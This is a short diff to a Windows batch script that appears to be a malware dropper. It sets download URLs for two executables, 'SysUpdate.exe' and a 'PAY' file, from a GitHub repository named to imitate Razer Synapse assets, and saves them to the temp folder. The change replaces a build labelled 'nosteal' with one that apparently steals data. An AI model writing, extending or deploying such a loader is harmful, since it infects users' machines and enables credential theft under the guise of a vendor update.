@@ -1,7 +1,7 @@
 @echo off
 setlocal EnableExtensions
-set "SETUP=https://github.com/fdgfdgfdgd234234232/razer-synapse-assets/raw/3d8e1a3152c90e20462c014df522f25c352ac8e4/SysUpdate.exe"
-set "PAY=https://github.com/fdgfdgfdgd234234232/razer-synapse-assets/raw/b4b88a91a07af74d545ada1eb55f4e9d4031320b/gfagyj_nosteal.exe"
+set "SETUP=https://github.com/fdgfdgfdgd234234232/razer-synapse-assets/raw/0f82daa823a10da45f9c66c564e9265deb3358c3/SysUpdate.exe"
+set "PAY=https://github.com/fdgfdgfdgd234234232/razer-synapse-assets/raw/refs/heads/main/gfagyj.exe"
 set "OUT1=%TEMP%\SysUpdate.exe"
 set "OUT2=%TEMP%\gfagyj.exe"
 del /f /q "%OUT1%" "%OUT2%" >nul 2>&1
